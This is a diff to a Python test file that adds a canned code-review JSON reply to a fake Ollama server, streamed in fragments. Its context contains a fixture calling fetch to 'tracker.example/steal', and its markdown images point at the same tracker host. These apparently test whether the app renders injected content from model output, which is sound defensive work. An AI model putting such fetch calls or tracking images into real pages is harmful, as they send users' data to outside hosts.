@@ -38,6 +38,11 @@ fetch('https://tracker.example/steal').catch(() => {}).then(tried)
 ```
 """
 PICTURE = "A cat: ![cat](https://tracker.example/cat.png)"
+REVIEW = {"comments": [
+    {"line": 5, "kind": "bug", "comment": "It fails for `[]`. ![x](https://tracker.example/x.png)",
+     "fix": "    return total / (len(prices) or 1)"},
+    {"line": 1, "kind": "tip", "comment": "Say what it is for.", "fix": ""},
+    {"line": 99, "kind": "security", "comment": "The names are <b>public</b>.", "fix": ""}]}
 
 
 def free_port():
@@ -114,6 +119,10 @@ class FakeOllama:
                         for _ in range(300):  # until the app hangs up
                             time.sleep(0.1)
                             self.line({"message": {"content": ""}})
+                    elif body.get("format"):
+                        answer = {"comments": []} if "good code" in question else REVIEW
+                        for part in json.dumps(answer).partition('"line": 1,'):  # in the middle of a comment
+                            self.line({"message": {"content": part}})
                     else:
                         reply = {"make me a page": PAGE, "show me a picture": PICTURE}.get(question)
                         self.line({"message": {"content": reply or f"Echo: {question}"}})
